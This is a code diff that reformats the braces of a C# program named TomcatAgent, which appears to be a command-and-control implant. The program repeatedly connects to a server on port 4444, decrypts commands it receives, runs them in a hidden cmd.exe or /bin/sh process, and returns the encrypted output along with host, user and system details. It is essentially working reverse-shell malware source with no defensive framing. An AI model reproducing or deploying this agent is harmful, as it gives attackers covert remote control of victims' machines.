@@ -7,22 +7,16 @@ using System.Security.Cryptography;
 using System.Diagnostics;
 using System.Linq;
 
-class TomcatAgent
-{
+class TomcatAgent {
     private const string SERVER_HOST = "0.0.0.0";
     private const int SERVER_PORT = 4444;
     private static byte[] key;
 
-    static void Main(string[] args)
-    {
-        while (true)
-        {
-            try
-            {
+    static void Main(string[] args) {
+        while (true) {
+            try {
                 ConnectToServer();
-            }
-            catch (Exception e)
-            {
+            } catch (Exception e) {
                 Console.WriteLine($"[-] Error: {e.Message}");
             }
 
@@ -31,27 +25,20 @@ class TomcatAgent
         }
     }
 
-    static string GetLocalIP()
-    {
-        try
-        {
-            using (Socket socket = new Socket(AddressFamily.InterNetwork, SocketType.Dgram, 0))
-            {
+    static string GetLocalIP() {
+        try {
+            using (Socket socket = new Socket(AddressFamily.InterNetwork, SocketType.Dgram, 0)) {
                 socket.Connect("8.8.8.8", 80);
                 IPEndPoint endPoint = socket.LocalEndPoint as IPEndPoint;
                 return endPoint.Address.ToString();
             }
-        }
-        catch
-        {
+        } catch {
             return "N/A";
         }
     }
 
-    static string FernetDecrypt(byte[] token, byte[] key)
-    {
-        try
-        {
+    static string FernetDecrypt(byte[] token, byte[] key) {
+        try {
             byte[] decoded = Convert.FromBase64String(Encoding.UTF8.GetString(token));
 
             if (decoded.Length < 57)
@@ -76,8 +63,7 @@ class TomcatAgent
             byte[] encryptionKey = SHA256.Create().ComputeHash(Concat(key, Encoding.UTF8.GetBytes("encryption")));
             Array.Resize(ref encryptionKey, 32);
 
-            using (HMACSHA256 hmac = new HMACSHA256(signingKey))
-            {
+            using (HMACSHA256 hmac = new HMACSHA256(signingKey)) {
                 byte[] payloadToVerify = new byte[decoded.Length - 32];
                 Array.Copy(decoded, 0, payloadToVerify, 0, payloadToVerify.Length);
 
@@ -87,31 +73,25 @@ class TomcatAgent
                     return null;
             }
 
-            using (Aes aes = Aes.Create())
-            {
+            using (Aes aes = Aes.Create()) {
                 aes.Key = encryptionKey.Take(16).ToArray();
                 aes.IV = iv;
                 aes.Mode = CipherMode.CBC;
                 aes.Padding = PaddingMode.PKCS7;
 
-                using (ICryptoTransform decryptor = aes.CreateDecryptor())
-                {
+                using (ICryptoTransform decryptor = aes.CreateDecryptor()) {
                     byte[] plaintext = decryptor.TransformFinalBlock(ciphertext, 0, ciphertext.Length);
                     return Encoding.UTF8.GetString(plaintext);
                 }
             }
-        }
-        catch (Exception e)
-        {
+        } catch (Exception e) {
             Console.WriteLine($"[-] Decrypt error: {e.Message}");
             return null;
         }
     }
 
-    static byte[] FernetEncrypt(string data, byte[] key)
-    {
-        try
-        {
+    static byte[] FernetEncrypt(string data, byte[] key) {
+        try {
             byte version = 0x80;
             long timestamp = DateTimeOffset.UtcNow.ToUnixTimeSeconds();
 
@@ -122,21 +102,18 @@ class TomcatAgent
             Array.Resize(ref encryptionKey, 32);
 
             byte[] iv = new byte[16];
-            using (RNGCryptoServiceProvider rng = new RNGCryptoServiceProvider())
-            {
+            using (RNGCryptoServiceProvider rng = new RNGCryptoServiceProvider()) {
                 rng.GetBytes(iv);
             }
 
             byte[] ciphertext;
-            using (Aes aes = Aes.Create())
-            {
+            using (Aes aes = Aes.Create()) {
                 aes.Key = encryptionKey.Take(16).ToArray();
                 aes.IV = iv;
                 aes.Mode = CipherMode.CBC;
                 aes.Padding = PaddingMode.PKCS7;
 
-                using (ICryptoTransform encryptor = aes.CreateEncryptor())
-                {
+                using (ICryptoTransform encryptor = aes.CreateEncryptor()) {
                     byte[] plaintextBytes = Encoding.UTF8.GetBytes(data);
                     ciphertext = encryptor.TransformFinalBlock(plaintextBytes, 0, plaintextBytes.Length);
                 }
@@ -148,50 +125,38 @@ class TomcatAgent
 
             byte[] payload = Concat(new byte[] { version }, timestampBytes, iv, ciphertext);
 
-            using (HMACSHA256 hmac = new HMACSHA256(signingKey))
-            {
+            using (HMACSHA256 hmac = new HMACSHA256(signingKey)) {
                 byte[] hmacDigest = hmac.ComputeHash(payload);
                 byte[] token = Concat(payload, hmacDigest);
                 return Encoding.UTF8.GetBytes(Convert.ToBase64String(token));
             }
-        }
-        catch (Exception e)
-        {
+        } catch (Exception e) {
             Console.WriteLine($"[-] Encrypt error: {e.Message}");
             return null;
         }
     }
 
-    static byte[] Concat(params byte[][] arrays)
-    {
+    static byte[] Concat(params byte[][] arrays) {
         int totalLength = arrays.Sum(a => a.Length);
         byte[] result = new byte[totalLength];
         int offset = 0;
-        foreach (byte[] array in arrays)
-        {
+        foreach (byte[] array in arrays) {
             Buffer.BlockCopy(array, 0, result, offset, array.Length);
             offset += array.Length;
         }
         return result;
     }
 
-    static string ExecuteCommand(string command, string hostname, string user, string os, string arch, string agentIP)
-    {
-        if (command == "SYSINFO")
-        {
+    static string ExecuteCommand(string command, string hostname, string user, string os, string arch, string agentIP) {
+        if (command == "SYSINFO") {
             return $"OS: {os}\nHostname: {hostname}\nUser: {user}\nArch: {arch}\nAgent IP: {agentIP}\n.NET Version: {Environment.Version}\nCurrent Dir: {Directory.GetCurrentDirectory()}";
-        }
-        else if (command == "SCREENSHOT")
-        {
+        } else if (command == "SCREENSHOT") {
             return "ERROR: Screenshot not supported in C# agent";
-        }
-        else if (command.ToLower() == "exit" || command.ToLower() == "quit" || command.ToLower() == "disconnect")
-        {
+        } else if (command.ToLower() == "exit" || command.ToLower() == "quit" || command.ToLower() == "disconnect") {
             return "Agent disconnecting...";
         }
 
-        try
-        {
+        try {
             ProcessStartInfo psi = new ProcessStartInfo();
             psi.FileName = os.Contains("Windows") ? "cmd.exe" : "/bin/sh";
             psi.Arguments = os.Contains("Windows") ? $"/c {command}" : $"-c \"{command}\"";
@@ -200,8 +165,7 @@ class TomcatAgent
             psi.UseShellExecute = false;
             psi.CreateNoWindow = true;
 
-            using (Process process = Process.Start(psi))
-            {
+            using (Process process = Process.Start(psi)) {
                 string output = process.StandardOutput.ReadToEnd();
                 string error = process.StandardError.ReadToEnd();
                 process.WaitForExit();
@@ -209,19 +173,15 @@ class TomcatAgent
                 string result = output + error;
                 return string.IsNullOrEmpty(result) ? "Command executed (no output)" : result;
             }
-        }
-        catch (Exception e)
-        {
+        } catch (Exception e) {
             return $"ERROR: {e.Message}";
         }
     }
 
-    static void ConnectToServer()
-    {
+    static void ConnectToServer() {
         Console.WriteLine($"[*] Connecting to {SERVER_HOST}:{SERVER_PORT}");
 
-        using (TcpClient client = new TcpClient())
-        {
+        using (TcpClient client = new TcpClient()) {
             client.Connect(SERVER_HOST, SERVER_PORT);
 
             Console.WriteLine("[+] Connected!");
@@ -255,13 +215,11 @@ class TomcatAgent
 
             stream.ReadTimeout = 300000;
 
-            while (true)
-            {
+            while (true) {
                 byte[] buffer = new byte[8192];
                 int bytesRead = stream.Read(buffer, 0, buffer.Length);
 
-                if (bytesRead == 0)
-                {
+                if (bytesRead == 0) {
                     Console.WriteLine("[-] Connection closed by server");
                     break;
                 }
@@ -271,8 +229,7 @@ class TomcatAgent
 
                 string command = FernetDecrypt(encryptedCmd, key);
 
-                if (command == null)
-                {
+                if (command == null) {
                     Console.WriteLine("[-] Failed to decrypt command");
                     continue;
                 }
@@ -282,15 +239,13 @@ class TomcatAgent
 
                 string output = ExecuteCommand(command, hostname, user, os, arch, agentIP);
 
-                if (output.Length > 1000000)
-                {
+                if (output.Length > 1000000) {
                     output = output.Substring(0, 1000000) + "\n...[OUTPUT TRUNCATED - TOO LARGE]";
                 }
 
                 byte[] encryptedOutput = FernetEncrypt(output, key);
 
-                if (encryptedOutput == null)
-                {
+                if (encryptedOutput == null) {
                     Console.WriteLine("[-] Failed to encrypt output");
                     continue;
                 }
@@ -301,8 +256,7 @@ class TomcatAgent
 
                 Console.WriteLine($"[+] Response sent ({encryptedOutput.Length} bytes)");
 
-                if (command.ToLower() == "exit" || command.ToLower() == "quit" || command.ToLower() == "disconnect")
-                {
+                if (command.ToLower() == "exit" || command.ToLower() == "quit" || command.ToLower() == "disconnect") {
                     break;
                 }
             }
